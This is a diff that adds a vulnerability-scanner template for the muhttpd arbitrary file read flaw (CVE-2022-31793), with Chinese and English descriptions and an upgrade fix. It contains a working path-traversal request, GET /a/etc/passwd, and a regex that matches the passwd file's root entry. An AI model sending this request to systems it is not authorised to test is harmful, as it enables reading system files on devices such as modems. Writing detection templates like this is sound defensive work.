@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-muhttpd-fileread
+CVEId: "CVE-2022-31793"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/a/etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "URL 前缀处理缺陷导致路径逃逸读取 /etc/passwd"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: muhttpd
+Lang:
+  - c
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: muhttpd 任意文件读取漏洞
+    Description: |
+      muhttpd 1.1.7 之前版本对 URL 路径前缀处理不当，请求 /a/etc/passwd 等形式可读取系统任意文件。
+      判定依据：响应包含 root:x:0:0 格式的 passwd 记录，正常页面不会包含。
+      已知边界：该服务器常见于 ARRIS 调制解调器等嵌入式设备。
+    Solution: |
+      升级 muhttpd 至 1.1.7 及以上版本。
+  en:
+    Name: muhttpd Arbitrary File Read
+    Description: |
+      muhttpd before 1.1.7 mishandles URL path prefixes, letting /a/etc/passwd read arbitrary files. Detection: response contains a passwd record like root:x:0:0.
+      Known limits: commonly seen on ARRIS modems.
+    Solution: |
+      Upgrade muhttpd to 1.1.7 or later.
